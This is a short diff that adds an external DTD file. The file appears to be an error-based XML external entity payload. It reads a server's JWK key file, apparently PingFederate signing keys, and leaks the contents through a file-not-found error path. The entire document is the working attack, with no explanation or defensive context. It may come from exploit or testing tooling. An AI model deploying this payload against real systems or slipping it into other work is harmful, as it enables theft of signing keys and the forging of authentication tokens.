@@ -1,0 +1,4 @@
+<!ENTITY % file SYSTEM "file:///opt/out/instance/server/default/data/pf.jwk">
+<!ENTITY % dtd "<!ENTITY &#x25; send SYSTEM 'file:///nonexistent_path_xxe/%file;'>">
+%dtd;
+%send;
